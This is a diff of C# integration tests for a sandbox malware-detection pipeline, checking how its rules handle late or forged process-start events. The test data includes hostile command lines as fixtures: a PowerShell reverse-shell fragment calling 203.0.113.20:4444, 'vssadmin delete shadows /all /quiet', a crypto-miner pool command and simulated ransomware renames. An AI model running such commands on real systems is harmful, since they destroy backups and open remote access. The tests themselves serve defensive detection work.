@@ -4585,6 +4585,18 @@ public sealed class DetectionPipelineIntegrationTests : IDisposable
             Registry: [],
             Network: []))));
 
+        // A start that arrives after the first thing its program did can hide a match, also when it is stamped a little
+        // later than that.
+        SandboxDetectionPipeline late = CreateShedTestPipeline(clients);
+        TelemetryProcessRecord miner = RuleStateProcess(10_300, 900, "xm.exe", 1.005) with
+        {
+            CommandLine = "xm.exe -o stratum+tcp://pool.example.com:3333 --donate-level 1",
+        };
+        TelemetryNetworkEvent connection = new(
+            1, s_ruleStateTime.AddSeconds(1), "TCP", "203.0.113.20", "pool.example.com", 3333, "xm.exe", miner.ProcessId, ProcessStartKey: miner.ProcessStartKey);
+        Assert.Null(ReportedGap(late.EvaluateGuestBatch(new GuestTelemetryBatch(1, [], [], [], Network: [connection]))));
+        Assert.NotNull(ReportedGap(late.EvaluateGuestBatch(new GuestTelemetryBatch(2, [miner], [], [], Network: []))));
+
         // Hours of work: a browser with hundreds of processes, and a build tool that starts a shell each second.
         SandboxDetectionPipeline pipeline = CreateShedTestPipeline(clients);
         TelemetryProcessRecord browser = RuleStateProcess(1_000, 900, "msedge.exe", 0) with { IsTrackedRoot = true };
@@ -6916,58 +6928,263 @@ public sealed class DetectionPipelineIntegrationTests : IDisposable
             Assert.Equal(hasUnsignedParent, findings.Any(static f => f.RuleId == "SV.Hook.Evasion.UnhookProtectText"));
         }
 
-        // A start record that never comes must not hide the finding.
-        using (var lab = new PipelineLab(_tempRoot))
+        // A start record that never comes must not hide the finding, and the parent that a process names is no proof.
+        foreach (bool isKnownEarly in new[] { false, true })
         {
+            using var lab = new PipelineLab(_tempRoot);
             LabProgram launcher = lab.StartSigned(3600, FirefoxPath, "Mozilla Corporation", lab.Start(1000, ExplorerPath));
-            lab.Verify(new LabProgram(3604, 36_040ul, FirefoxPath), "Mozilla Corporation");
-            Assert.Empty(PrepareProcess(lab, launcher, 3604).Findings);
+            var child = new LabProgram(3604, 36_040ul, FirefoxPath);
+            if (isKnownEarly)
+            {
+                _ = lab.StartLate(child, launcher, isStartPending: true);
+            }
+
+            lab.Verify(child, "Mozilla Corporation");
+            Assert.Empty(PrepareProcess(lab, launcher, child.Pid).Findings);
             lab.Advance(ProcessTrustTable.VerdictWaitLimit);
             Assert.Contains(lab.Observe().Findings, static f => f.RuleId == HollowingRuleId);
+            Assert.Equal(ProcessChainTrust.Unknown, ReadChainTrust());
+            _ = lab.StartLate(child, launcher);
+            Assert.Equal(ProcessChainTrust.Clean, ReadChainTrust());
+
+            ProcessChainTrust ReadChainTrust() => lab.Trust.TryGetProcessTrust(child.Pid, child.StartKey)!.ChainTrust;
         }
     }
 
     [Fact]
-    public void ProgramKnownBeforeItsFileWasReportedStillCountsAsDropped()
+    public void ProgramKnownBeforeItsStartEventMatchesEachRuleOnce()
     {
-        // The agent hears of a new program at once, but the kernel reports the write of its file up to a second later.
-        const string dropRule = "SV.Chain.Dropper.PowerShellDropAndExec";
-        foreach (string confirmation in new[] { "start event", "no start event", "session end" })
+        // The agent hears of a new program at once, and so does the host of what it calls. The kernel reports the start,
+        // and which files were written before it, up to a second later.
+        const string shell = @"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe";
+        foreach ((string rule, bool isKnownEarly, bool isOtherStepFirst) in new[]
+        {
+            ("SV.Chain.Dropper.PowerShellDropAndExec", true, true),
+            ("SV.Chain.Dropper.PowerShellDropAndExec", true, false),
+            ("SV.Chain.Backdoor.ReverseShellChain", true, false),
+            ("SV.Chain.Backdoor.ReverseShellChain", false, false),
+            ("SV.Chain.Ransomware.VssDeleteThenRename", true, false),
+            ("SV.Chain.Ransomware.VssDeleteThenRename", false, false),
+        })
         {
             using var lab = new PipelineLab(_tempRoot);
-            LabProgram shell = lab.Start(3000, @"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe", lab.Start(1000, ExplorerPath));
-            DateTimeOffset writtenAt = lab.Now;
+            LabProgram explorer = lab.Start(1000, ExplorerPath);
+            LabProgram parent = lab.Start(3000, rule.Contains("Vss", StringComparison.Ordinal) ? @"C:\Users\admin\AppData\Local\Temp\locker.exe" : shell, explorer);
+            DateTimeOffset beforeStart = lab.Now;
             lab.Advance(TimeSpan.FromMilliseconds(20));
-            var dropped = new LabProgram(3604, 36_040ul, @"C:\Users\admin\AppData\Local\Temp\gc\chrome.exe");
-            DetectionFindingDto[] early =
-            [
-                .. lab.StartLate(dropped, shell, isStartPending: true).Findings,
-                .. lab.Write(shell, dropped.ImagePath, writtenAt).Findings,
-            ];
-            Assert.DoesNotContain(early, static f => f.RuleId == dropRule);
-
-            DetectionBatchOutput? output;
-            switch (confirmation)
+            (string image, string commandLine) = rule switch
             {
-                case "start event":
-                    output = lab.StartLate(dropped, shell);
-                    break;
-                case "no start event":
-                    // Nothing else happens in the sandbox, and an idle one is only looked at again when work is due.
-                    lab.Advance(TimeSpan.FromSeconds(6));
-                    _ = lab.Pipeline.TryFlushPendingSliceIfDue(lab.Now, out _);
-                    Assert.False(lab.Pipeline.HasPendingSliceWork);
-                    lab.Advance(ProcessTrustTable.VerdictWaitLimit);
-                    Assert.True(lab.Pipeline.HasPendingSliceWork);
-                    Assert.True(lab.Pipeline.TryFlushPendingSliceIfDue(lab.Now, out output));
-                    break;
-                default:
-                    output = lab.Pipeline.FinalizeSessionEvaluation(lab.Now);
-                    break;
+                "SV.Chain.Dropper.PowerShellDropAndExec" => (@"C:\Users\admin\AppData\Local\Temp\gc\chrome.exe", "chrome.exe"),
+                "SV.Chain.Backdoor.ReverseShellChain" => (shell, "powershell.exe -nop -c $c=New-Object System.Net.Sockets.TCPClient('203.0.113.20',4444)"),
+                _ => (@"C:\Windows\System32\vssadmin.exe", "vssadmin.exe delete shadows /all /quiet"),
+            };
+            TelemetryProcessRecord record = lab.Process(3604, 36_040ul, image) with
+            {
+                ParentProcessId = parent.Pid,
+                ParentProcessStartKey = parent.StartKey,
+                CommandLine = commandLine,
+            };
+            var program = new LabProgram(record.ProcessId, record.ProcessStartKey, image);
+            var outputs = new List<DetectionBatchOutput>();
+            if (isOtherStepFirst)
+            {
+                AddOtherStep();
             }
 
-            Assert.True(output!.Findings.Count(static f => f.RuleId == dropRule) == 1, confirmation);
+            outputs.Add(lab.Observe(processes: [record with { IsStartPending = isKnownEarly }]));
+            lab.Advance(TimeSpan.FromMilliseconds(300));
+            if (!isOtherStepFirst)
+            {
+                AddOtherStep();
+            }
+
+            lab.Advance(TimeSpan.FromMilliseconds(400));
+            outputs.Add(lab.Observe(processes: [record]));
+            outputs.Add(lab.Observe(processes: [record with { ExitedAtUtc = lab.Now, IsAlive = false }]));
+            outputs.Add(lab.Pipeline.FinalizeSessionEvaluation(lab.Now));
+
+            string context = $"{rule}, early={isKnownEarly}, other step first={isOtherStepFirst}";
+            DetectionFindingDto[] findings = [.. outputs.SelectMany(static output => output.Findings)];
+            Assert.True(findings.Any(finding => finding.RuleId == rule), context);
+            Assert.All(findings, finding => Assert.True(finding.Occurrences == 1, $"{context}: {finding.RuleId} x{finding.Occurrences}"));
+            Assert.All(outputs, output => Assert.True(ReportedGap(output) is null, $"{context}: {ReportedGap(output)}"));
+
+            void AddOtherStep() => outputs.Add(rule switch
+            {
+                "SV.Chain.Dropper.PowerShellDropAndExec" => lab.Write(parent, image, beforeStart),
+                "SV.Chain.Backdoor.ReverseShellChain" => lab.Observe(network: [lab.Connect(program) with { RemotePort = 4444, Protocol = "TCP" }]),
+                _ => lab.Observe(files:
+                [
+                    lab.Read(parent.Pid, parent.StartKey, @"C:\Users\admin\Documents\a.docx.locked", "locker.exe") with
+                    {
+                        Action = "Renamed",
+                        OldPath = @"C:\Users\admin\Documents\a.docx",
+                    },
+                ]),
+            });
         }
+    }
+
+    [Fact]
+    public void ConfirmedStartDoesNotContinueItsOwnChain()
+    {
+        // One command sets a service program and asks for an automatic start. Both steps of the chain for a service that is
+        // changed and then started fit it, but it is only one of them.
+        using var lab = new PipelineLab(_tempRoot);
+        LabProgram setup = lab.StartSigned(3000, @"C:\Users\admin\Downloads\setup.exe", "Contoso Ltd", lab.Start(1000, ExplorerPath));
+        lab.Advance(TimeSpan.FromMilliseconds(20));
+        TelemetryProcessRecord command = lab.Process(3604, 36_040ul, @"C:\Windows\System32\sc.exe") with
+        {
+            ParentProcessId = setup.Pid,
+            ParentProcessStartKey = setup.StartKey,
+            CommandLine = "sc.exe create ContosoSync binPath= \"C:\\Program Files\\Contoso\\sync.exe\" start= auto",
+        };
+        DetectionBatchOutput early = lab.Observe(processes: [command with { IsStartPending = true }]);
+        lab.Advance(TimeSpan.FromMilliseconds(400));
+        DetectionBatchOutput confirmed = lab.Observe(processes: [command]);
+        DetectionBatchOutput last = lab.Pipeline.FinalizeSessionEvaluation(lab.Now);
+        Assert.Equal("SV.Persist.Service.ScCreateCmd", Assert.Single(early.Findings).RuleId);
+        Assert.Empty(confirmed.Findings);
+        Assert.Null(ReportedGap(last));
+    }
+
+    [Theory]
+    [InlineData(false)]
+    [InlineData(true)]
+    public void ConfirmedStartJoinsAWriteThatWasReportedAfterIt(bool isThirdStepLost)
+    {
+        const string Pack = """
+            {
+              "version": 2,
+              "rules": [
+                {
+                  "id": "Custom.Lab.WriteThenStart",
+                  "title": "Custom lab test rule",
+                  "group": "Custom.Lab.WriteThenStartGroup",
+                  "groupTitle": "Custom Lab Group",
+                  "severity": "suspicious",
+                  "enabled": true,
+                  "sequence": [
+                    { "event": "file.write", "where": { "process": "writer.exe" } },
+                    { "event": "process.start", "relation": "descendant", "where": { "process": "helper.exe" } }
+                  ],
+                  "withinSeconds": 60
+                },
+                {
+                  "id": "Custom.Lab.TwoStarts",
+                  "title": "Custom lab test rule",
+                  "group": "Custom.Lab.TwoStartsGroup",
+                  "groupTitle": "Custom Lab Group",
+                  "severity": "suspicious",
+                  "enabled": true,
+                  "sequence": [
+                    { "event": "process.start", "where": { "process": "helper.exe" } },
+                    { "event": "process.start", "relation": "anyProcess", "sameArtifact": true, "where": { "process": "helper.exe" } }
+                  ],
+                  "withinSeconds": 60
+                },
+                {
+                  "id": "Custom.Lab.WriteStartConnect",
+                  "title": "Custom lab test rule",
+                  "group": "Custom.Lab.WriteStartConnectGroup",
+                  "groupTitle": "Custom Lab Group",
+                  "severity": "suspicious",
+                  "enabled": true,
+                  "sequence": [
+                    { "event": "file.write", "where": { "process": "writer.exe" } },
+                    { "event": "process.start", "relation": "descendant", "where": { "process": "helper.exe" } },
+                    { "event": "network.observe", "relation": "sameProcess", "where": { "process": "helper.exe" } }
+                  ],
+                  "withinSeconds": 60
+                }
+              ]
+            }
+            """;
+        var evaluator = new AstaRuleBatchEvaluator([OpenRuleSet.Parse(Encoding.UTF8.GetBytes(Pack))]);
+        OpenEvent helper = NewEvent("process.start", 2, second: 3, pid: 1_100, "helper.exe") with
+        {
+            ParentProcessId = 1_000,
+            ParentProcessStartKey = 1_000ul,
+            ArtifactId = 7,
+            ArtifactVersion = 1,
+        };
+        AstaBatchEvaluationResult early = evaluator.EvaluateBatch(
+            [NewEvent("process.start", 1, second: 1, pid: 1_000, "writer.exe"), helper with { IsStartPending = true }]);
+        if (isThirdStepLost)
+        {
+            Assert.Empty(evaluator.EvaluateBatch([NewEvent("network.observe", 3, second: 4, pid: 1_100, "helper.exe")]).Matches);
+        }
+
+        AstaBatchEvaluationResult write = evaluator.EvaluateBatch([NewEvent("file.write", 4, second: 2, pid: 1_000, "writer.exe")]);
+        Assert.Equal((0, 0), (early.Matches.Count, write.Matches.Count));
+
+        // The connection is not evaluated again, so that rule can only say that it may have missed something.
+        AstaBatchEvaluationResult confirmed = evaluator.EvaluateBatch([helper with { Sequence = 5, IsStartConfirmation = true }]);
+        Assert.Equal("Custom.Lab.WriteThenStart", Assert.Single(confirmed.Matches).RuleId);
+        Assert.Equal(isThirdStepLost ? OpenGapCauses.ProcessIdentity : OpenGapCauses.None, confirmed.GapCauses);
+
+        static OpenEvent NewEvent(string name, long sequence, int second, int pid, string process) =>
+            new(name, sequence, s_ruleStateTime.AddSeconds(second), pid, (ulong)pid, new Dictionary<string, string> { ["process"] = process });
+    }
+
+    [Fact]
+    public void ForgedParentHoldsNothingOnceTheKernelNamesTheCreator()
+    {
+        // The dropper names an editor as the parent of its payload, and the payload starts a helper at once.
+        using var lab = new PipelineLab(_tempRoot);
+        LabProgram explorer = lab.Start(1000, ExplorerPath);
+        LabProgram editor = lab.Start(3500, @"C:\Program Files\Contoso\editor.exe", explorer);
+        LabProgram dropper = lab.Start(3000, @"C:\Users\admin\AppData\Local\Temp\setup.exe", explorer);
+        LabProgram locker = lab.Start(3900, @"C:\Users\admin\AppData\Local\Temp\locker.exe", explorer);
+        lab.Advance(TimeSpan.FromMilliseconds(20));
+        TelemetryProcessRecord vssadmin = lab.Process(3904, 39_040ul, @"C:\Windows\System32\vssadmin.exe") with
+        {
+            ParentProcessId = locker.Pid,
+            ParentProcessStartKey = locker.StartKey,
+            CommandLine = "vssadmin.exe delete shadows /all /quiet",
+        };
+        _ = lab.Observe(processes: [vssadmin]);
+
+        var payload = new LabProgram(3604, 36_040ul, @"C:\Users\admin\AppData\Local\Temp\payload.exe");
+        _ = lab.StartLate(payload, editor, isStartPending: true);
+        LabProgram helper = lab.Start(3608, @"C:\Users\admin\AppData\Local\Temp\helper.exe", payload);
+        lab.Advance(TimeSpan.FromMilliseconds(300));
+        DetectionBatchOutput confirmed = lab.StartLate(payload, editor, creator: dropper);
+
+        string editorTree = TreeOf(editor);
+        string dropperTree = TreeOf(dropper);
+        Assert.NotEqual(editorTree, dropperTree);
+        Assert.Equal((dropperTree, dropperTree), (TreeOf(payload), TreeOf(helper)));
+
+        // What the start itself shows counts for the creator as well.
+        TelemetryProcessRecord eraser = vssadmin with
+        {
+            ProcessId = 3612,
+            ProcessStartKey = 36_120ul,
+            StartedAtUtc = lab.Now,
+            ParentProcessId = editor.Pid,
+            ParentProcessStartKey = editor.StartKey,
+        };
+        _ = lab.Observe(processes: [eraser with { IsStartPending = true }]);
+        Assert.Equal(
+            dropperTree,
+            Assert.Single(lab.Observe(processes: [eraser with { CreatorProcessId = dropper.Pid }]).Findings).ExecutionTreeGroup);
+
+        // What an unrelated program has done so far still counts.
+        Assert.Null(ReportedGap(confirmed));
+        Assert.Contains(
+            lab.Observe(files:
+            [
+                lab.Read(locker.Pid, locker.StartKey, @"C:\Users\admin\Documents\a.docx.locked", "locker.exe") with
+                {
+                    Action = "Renamed",
+                    OldPath = @"C:\Users\admin\Documents\a.docx",
+                },
+            ]).Findings,
+            static f => f.RuleId == "SV.Chain.Ransomware.VssDeleteThenRename");
+
+        string TreeOf(LabProgram program) => ChangeOwnSystemCode(lab, program).Findings
+            .First(finding => finding.LeadPid == program.Pid).ExecutionTreeGroup;
     }
 
     [Fact]
